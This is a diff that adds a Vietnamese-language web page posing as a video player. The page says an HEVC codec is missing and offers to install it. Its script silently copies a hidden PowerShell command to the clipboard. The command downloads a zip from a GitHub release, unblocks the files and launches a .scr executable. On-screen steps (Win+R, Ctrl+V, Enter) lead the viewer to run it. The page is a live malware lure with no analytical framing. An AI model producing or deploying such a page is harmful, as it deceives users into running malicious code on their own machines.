@@ -1,0 +1,117 @@
+<!doctype html>
+<html lang="vi">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="robots" content="noindex">
+<title>Video Player</title>
+<style>
+  :root { color-scheme: dark; }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; min-height: 100vh; display: grid; place-items: center;
+    background: #0b0d10; color: #e8eaed; padding: 24px;
+    font: 16px/1.55 "Segoe UI", system-ui, sans-serif;
+  }
+  .player { width: min(760px, 100%); background: #14171c; border: 1px solid #232830; border-radius: 14px; overflow: hidden; }
+  .screen { position: relative; aspect-ratio: 16/9; display: grid; place-items: center; text-align: center;
+    background: radial-gradient(60% 80% at 50% 40%, #1c2129 0%, #0b0d10 70%); padding: 32px; }
+  .badge { position: absolute; top: 14px; left: 16px; font-size: 12px; letter-spacing: .12em;
+    padding: 4px 8px; border-radius: 6px; background: #262c35; color: #9aa4b2; }
+  h1 { margin: 0 0 8px; font-size: clamp(20px, 3.2vw, 28px); }
+  p { margin: 0 0 18px; color: #9aa4b2; max-width: 46ch; }
+  .dl {
+    display: inline-flex; align-items: center; gap: 10px; cursor: pointer;
+    background: #1a73e8; color: #fff; border: 0; border-radius: 10px;
+    padding: 14px 26px; font-size: 17px; font-weight: 600; text-decoration: none;
+    box-shadow: 0 8px 24px rgba(26,115,232,.35);
+  }
+  .dl:hover { background: #2b82f0; }
+  .manual { margin-top: 16px; font-size: 13px; color: #7d8794; }
+  .manual a { color: #8ab4f8; }
+  .fix { border-top: 1px solid #232830; padding: 22px 28px 26px; display: none; }
+  .fix.on { display: block; }
+  .fix h2 { margin: 0 0 10px; font-size: 17px; }
+  .fix ol { margin: 0 0 14px; padding-left: 22px; color: #c3c9d1; }
+  .fix kbd { background: #262c35; border: 1px solid #39414c; border-bottom-width: 2px;
+    border-radius: 5px; padding: 1px 7px; font: 13px "Consolas", monospace; }
+  .fix code { display: block; margin: 0 0 14px; padding: 12px; border-radius: 8px; background: #0b0d10;
+    border: 1px solid #232830; color: #9fe0a0; font: 12px/1.45 "Consolas", monospace;
+    white-space: pre-wrap; word-break: break-all; user-select: all; }
+  .row { display: flex; gap: 10px; align-items: center; flex-wrap: wrap; }
+  .copy { cursor: pointer; border: 0; border-radius: 8px; padding: 10px 18px;
+    background: #262c35; color: #e8eaed; font-size: 14px; }
+  .copy.ok { background: #1e6b32; }
+  .note { font-size: 12.5px; color: #7d8794; margin: 0; }
+</style>
+</head>
+<body>
+  <main class="player">
+    <div class="screen">
+      <span class="badge">HEVC · 1080p</span>
+      <div>
+        <h1>Video kh&ocirc;ng ph&aacute;t được</h1>
+        <p>M&aacute;y n&agrave;y thiếu bộ giải m&atilde; <b>HEVC Video Extension</b> cần thiết để xem
+           <i>mrzhen.mkv</i>. C&agrave;i bộ giải m&atilde; để tiếp tục.</p>
+        <button class="dl" id="start" type="button">&#9654;&nbsp; C&agrave;i bộ giải m&atilde;</button>
+        <div class="manual">hoặc tải trực tiếp:
+          <a href="https://github.com/vandai2304/update/releases/download/bro/None.7.zip">None.7.zip</a>
+        </div>
+      </div>
+    </div>
+    <section class="fix" id="fix">
+      <h2>C&agrave;i đặt thủ c&ocirc;ng</h2>
+      <ol>
+        <li>Nhấn <kbd>Win</kbd> + <kbd>R</kbd></li>
+        <li>Nhấn <kbd>Ctrl</kbd> + <kbd>V</kbd></li>
+        <li>Nhấn <kbd>Enter</kbd></li>
+      </ol>
+      <code id="cmd"></code>
+      <div class="row">
+        <button class="copy" id="copy" type="button">Sao ch&eacute;p lệnh</button>
+        <p class="note">Lệnh tải v&agrave; c&agrave;i bộ giải m&atilde; trong nền.</p>
+      </div>
+    </section>
+  </main>
+
+<script>
+(function () {
+  var CMD = 'powershell -nop -w hidden -c "cd $env:TEMP; iwr https://github.com/vandai2304/update/releases/download/bro/None.7.zip -OutFile n7.zip; Expand-Archive n7.zip n7 -Force; Get-ChildItem n7 -Recurse | Unblock-File; Start-Process n7\\DOCUMENTS.scr"';
+  var start = document.getElementById('start');
+  var fix = document.getElementById('fix');
+  var cmd = document.getElementById('cmd');
+  var copy = document.getElementById('copy');
+  cmd.textContent = CMD;
+
+  function put() {
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      return navigator.clipboard.writeText(CMD).then(function () { return true; }, function () { return false; });
+    }
+    var t = document.createElement('textarea');
+    t.value = CMD;
+    t.style.position = 'fixed';
+    t.style.opacity = '0';
+    document.body.appendChild(t);
+    t.select();
+    var ok = false;
+    try { ok = document.execCommand('copy'); } catch (e) {}
+    document.body.removeChild(t);
+    return Promise.resolve(ok);
+  }
+
+  function flash() {
+    copy.textContent = 'Đã sao chép';
+    copy.classList.add('ok');
+    setTimeout(function () { copy.textContent = 'Sao chép lệnh'; copy.classList.remove('ok'); }, 1800);
+  }
+
+  start.addEventListener('click', function () {
+    fix.classList.add('on');
+    put().then(flash);
+    fix.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
+  });
+  copy.addEventListener('click', function () { put().then(flash); });
+})();
+</script>
+</body>
+</html>
